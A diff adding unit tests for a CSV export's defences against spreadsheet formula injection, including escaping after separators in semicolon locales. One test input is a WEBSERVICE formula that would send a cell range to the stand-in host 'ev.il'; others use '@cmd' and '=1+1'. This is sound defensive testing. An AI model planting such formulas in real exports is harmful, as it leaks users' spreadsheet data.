@@ -300,6 +300,41 @@ test("CSV: quoted when needed, formula-looking text neutralized, CRLF lines", ()
   assert.equal(toCsv(["a", "b"], [[1, "x,y"], [null, "z"]]), 'a,b\r\n1,"x,y"\r\n,z\r\n');
 });
 
+test("CSV: every leading formula character is neutralized", () => {
+  assert.equal(csvCell("=1+1"), "'=1+1");
+  assert.equal(csvCell("+1"), "'+1");
+  assert.equal(csvCell("-1"), "'-1");
+  assert.equal(csvCell("@SUM(A1)"), "'@SUM(A1)");
+  assert.equal(csvCell("\t=1+1"), "\"'\t'=1+1\"");
+  assert.equal(csvCell("\r=1+1"), "\"'\r'=1+1\"");
+});
+
+test("CSV: a semicolon or tab is quoted, so no locale's list separator splits the cell", () => {
+  assert.equal(csvCell("a;b"), '"a;b"');
+  assert.equal(csvCell("a\tb"), '"a\tb"');
+});
+
+test("CSV: a formula right after a separator or line break is neutralized too", () => {
+  // A ';'-locale spreadsheet reads a ','-separated row as one field per ';', so the quote
+  // that opens a cell mid-row is not honoured there: the text after a ';' must not start a formula.
+  assert.equal(csvCell("x;=1+1"), "\"x;'=1+1\"");
+  assert.equal(csvCell("x\t=1+1"), "\"x\t'=1+1\"");
+  assert.equal(csvCell("x,=1+1"), "\"x,'=1+1\"");
+  assert.equal(csvCell("x\n@cmd"), "\"x\n'@cmd\"");
+  assert.equal(csvCell("x; +1"), "\"x; '+1\"");
+  assert.equal(csvCell("x;-y;=z"), "\"x;'-y;'=z\"");
+  assert.equal(
+    csvCell("!;http://ev.il/;=WEBSERVICE(B2&ENCODEURL(CONCAT(A3:H40)))"),
+    "\"!;http://ev.il/;'=WEBSERVICE(B2&ENCODEURL(CONCAT(A3:H40)))\"",
+  );
+  // Read with ';' as the separator, the row has no field that starts a formula.
+  const row = toCsv(["name", "days"], [["x;=1+1;", 3]]).split("\r\n")[1];
+  for (const field of row.split(";")) assert.ok(!/^[=+\-@]/.test(field), field);
+  // Ordinary text is left alone.
+  assert.equal(csvCell("Ann-Marie O'Neil"), "Ann-Marie O'Neil");
+  assert.equal(csvCell("2026-01-05"), "2026-01-05");
+});
+
 test("a scheduled scrub is the system's change, made on the requesting admin's behalf", () => {
   const source = bySystem(CHANGE_PROCESSES.scheduledScrub, "boss");
   assert.deepEqual(source, { kind: "system", process: "scheduled_scrub", requestedBy: "boss" });
